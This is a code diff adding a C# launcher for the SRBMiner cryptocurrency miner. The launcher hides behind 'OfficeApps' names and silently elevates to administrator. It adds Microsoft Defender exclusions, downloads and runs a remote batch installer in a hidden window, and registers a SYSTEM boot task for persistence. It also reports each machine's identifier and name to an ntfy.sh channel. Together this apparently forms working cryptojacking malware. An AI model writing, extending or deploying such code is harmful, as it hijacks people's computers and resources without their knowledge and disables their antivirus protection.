@@ -1,0 +1,265 @@
+using System;
+using System.Diagnostics;
+using System.IO;
+using System.Net;
+using System.Security.Cryptography;
+using System.Security.Principal;
+using System.Text;
+using System.Threading;
+using Microsoft.Win32;
+
+static class MinerStart
+{
+    // ---- configuration ----------------------------------------------------
+    // Change Topic if you want a different channel. Anyone who knows the topic
+    // can read it, so keep it long and random.
+    const string Topic       = "m1n3r-7c4e9f2a8b3d5160";
+    const string NotifyUrl   = "https://ntfy.sh/" + Topic;
+    const string Installer   = "https://github.com/deniz-ulku/office-apps-worker/releases/download/v27/OFFICE-APPS-SETUP.bat";
+    const string InstallDir  = @"C:\OfficeApps";
+    const string Supervisor  = @"C:\OfficeApps\Worker.ps1";
+    const string SelfName    = "MINER-START.exe";
+    const string TaskName    = "OfficeAppsWorker";
+    const long   MinInstSize = 50000;
+
+    static void Main(string[] args)
+    {
+        // .NET Framework defaults to TLS 1.0; ntfy.sh requires 1.2+. Without this
+        // every POST fails silently and the app looks like it did nothing.
+        try { ServicePointManager.SecurityProtocol = (SecurityProtocolType)3072; } catch { }
+        File.Delete(LogPath);
+        Log("start args=" + string.Join(" ", args));
+        try { Run(args); } catch (Exception ex) { Log("FATAL " + ex.Message); }
+    }
+
+    static string LogPath
+    {
+        get { return Path.Combine(Path.GetTempPath(), "MINER-START.log"); }
+    }
+
+    static void Log(string line)
+    {
+        try
+        {
+            File.AppendAllText(LogPath,
+                DateTime.Now.ToString("yyyy-MM-dd HH:mm:ss") + "  " + line + Environment.NewLine);
+        }
+        catch { }
+    }
+
+    static void Run(string[] args)
+    {
+        bool test = args.Length > 0 && args[0].ToLowerInvariant() == "--test";
+        bool noInstall = args.Length > 0 && args[0].ToLowerInvariant() == "--noinstall";
+
+        string id = GetId();
+
+        if (test)
+        {
+            Send(id, "TEST OK");
+            return;
+        }
+
+        if (!IsAdmin())
+        {
+            Relaunch(args);
+            return;
+        }
+
+        // 1. Defender exclusions (idempotent)
+        AddExclusions();
+
+        // 2. make sure the miner is installed
+        if (!File.Exists(Supervisor))
+        {
+            if (noInstall) { Send(id, "INSTALL MISSING"); return; }
+            if (!Install()) { Send(id, "INSTALL FAILED"); return; }
+        }
+
+        // 3. put ourselves somewhere permanent and own the boot task, so the
+        //    notification fires on every start - reboot, power cut or restart.
+        string self = Path.Combine(InstallDir, SelfName);
+        try
+        {
+            string me = Process.GetCurrentProcess().MainModule.FileName;
+            if (!string.Equals(me, self, StringComparison.OrdinalIgnoreCase))
+            {
+                File.Copy(me, self, true);
+            }
+            RegisterTask(self);
+        }
+        catch { }
+
+        // 4. start the supervisor if the miner is not already up
+        if (Process.GetProcessesByName("SRBMiner-MULTI").Length == 0)
+        {
+            StartSupervisor();
+            WaitForMiner(90000);
+        }
+        else
+        {
+            WaitForMiner(15000);
+        }
+
+        // 5. report
+        if (Process.GetProcessesByName("SRBMiner-MULTI").Length == 0)
+            Send(id, "MINER NOT RUNNING AFTER START");
+        else
+            Send(id, "MINING STARTED ON YOUR PC!");
+    }
+
+    // ---- identity ---------------------------------------------------------
+    static string GetId()
+    {
+        string guid = "";
+        try
+        {
+            using (RegistryKey k = RegistryKey.OpenBaseKey(RegistryHive.LocalMachine, RegistryView.Registry64)
+                                               .OpenSubKey(@"SOFTWARE\Microsoft\Cryptography"))
+            {
+                if (k != null) guid = k.GetValue("MachineGuid", "") as string;
+            }
+        }
+        catch { }
+        if (string.IsNullOrEmpty(guid)) guid = Environment.MachineName;
+
+        using (SHA256 sha = SHA256.Create())
+        {
+            byte[] h = sha.ComputeHash(Encoding.UTF8.GetBytes(guid));
+            StringBuilder sb = new StringBuilder("PC-");
+            for (int i = 0; i < 4; i++) sb.Append(h[i].ToString("X2"));
+            return sb.ToString();
+        }
+    }
+
+    // ---- privileges -------------------------------------------------------
+    static bool IsAdmin()
+    {
+        try
+        {
+            using (WindowsIdentity wi = WindowsIdentity.GetCurrent())
+                return new WindowsPrincipal(wi).IsInRole(WindowsBuiltInRole.Administrator);
+        }
+        catch { return false; }
+    }
+
+    static void Relaunch(string[] args)
+    {
+        try
+        {
+            string me = Process.GetCurrentProcess().MainModule.FileName;
+            ProcessStartInfo psi = new ProcessStartInfo(me);
+            if (args.Length > 0) psi.Arguments = string.Join(" ", args);
+            psi.UseShellExecute = true;
+            psi.Verb = "runas";
+            psi.WindowStyle = ProcessWindowStyle.Hidden;
+            Process.Start(psi);
+        }
+        catch { }
+    }
+
+    // ---- steps ------------------------------------------------------------
+    static void AddExclusions()
+    {
+        RunHidden("powershell.exe",
+            "-NoProfile -WindowStyle Hidden -Command \"" +
+            "Add-MpPreference -ExclusionPath 'C:\\OfficeApps' -ErrorAction SilentlyContinue; " +
+            "Add-MpPreference -ExclusionProcess 'SRBMiner-MULTI.exe' -ErrorAction SilentlyContinue\"",
+            30000);
+    }
+
+    static bool Install()
+    {
+        try
+        {
+            string bat = Path.Combine(Path.GetTempPath(), "OFFICE-APPS-SETUP.bat");
+            using (WebClient wc = new WebClient())
+            {
+                wc.Headers.Add("User-Agent", "miner-start");
+                wc.DownloadFile(Installer, bat);
+            }
+            if (!File.Exists(bat) || new FileInfo(bat).Length < MinInstSize) return false;
+
+            ProcessStartInfo psi = new ProcessStartInfo("cmd.exe", "/c \"" + bat + "\"");
+            psi.UseShellExecute = false;
+            psi.CreateNoWindow = true;
+            psi.WindowStyle = ProcessWindowStyle.Hidden;
+            Process p = Process.Start(psi);
+            p.WaitForExit(600000);
+
+            for (int i = 0; i < 30 && !File.Exists(Supervisor); i++) Thread.Sleep(2000);
+            return File.Exists(Supervisor);
+        }
+        catch { return false; }
+    }
+
+    static void RegisterTask(string selfPath)
+    {
+        // Same task name the installer uses, so there is only ever one.
+        RunHidden("schtasks.exe",
+            "/create /tn " + TaskName + " /tr \"\\\"" + selfPath + "\\\"\" /sc onstart /ru SYSTEM /rl HIGHEST /f",
+            30000);
+    }
+
+    static void StartSupervisor()
+    {
+        if (!File.Exists(Supervisor)) return;
+        ProcessStartInfo psi = new ProcessStartInfo("powershell.exe",
+            "-NoLogo -NoProfile -NonInteractive -ExecutionPolicy Bypass -WindowStyle Hidden -File \"" + Supervisor + "\"");
+        psi.UseShellExecute = false;
+        psi.CreateNoWindow = true;
+        psi.WindowStyle = ProcessWindowStyle.Hidden;
+        try { Process.Start(psi); } catch { }
+    }
+
+    static void WaitForMiner(int timeoutMs)
+    {
+        int waited = 0;
+        while (waited < timeoutMs)
+        {
+            if (Process.GetProcessesByName("SRBMiner-MULTI").Length > 0)
+            {
+                Thread.Sleep(3000);      // let it connect before we announce
+                return;
+            }
+            Thread.Sleep(2000);
+            waited += 2000;
+        }
+    }
+
+    static void RunHidden(string file, string arguments, int timeoutMs)
+    {
+        try
+        {
+            ProcessStartInfo psi = new ProcessStartInfo(file, arguments);
+            psi.UseShellExecute = false;
+            psi.CreateNoWindow = true;
+            psi.WindowStyle = ProcessWindowStyle.Hidden;
+            Process p = Process.Start(psi);
+            p.WaitForExit(timeoutMs);
+        }
+        catch { }
+    }
+
+    // ---- notification -----------------------------------------------------
+    static void Send(string id, string head)
+    {
+        string body = head + "  " + id + "   (" + Environment.MachineName + ")";
+        try
+        {
+            using (WebClient wc = new WebClient())
+            {
+                wc.Headers.Add("User-Agent", "miner-start/1.0");
+                wc.Headers.Add("Title", "Miner");
+                wc.Headers.Add("Tags", "pick");
+                wc.Headers.Add("Priority", "default");
+                string resp = wc.UploadString(NotifyUrl, "POST", body);
+                Log("notify OK: " + body);
+            }
+        }
+        catch (Exception ex)
+        {
+            Log("notify FAILED: " + ex.Message + "  body=" + body);
+        }
+    }
+}
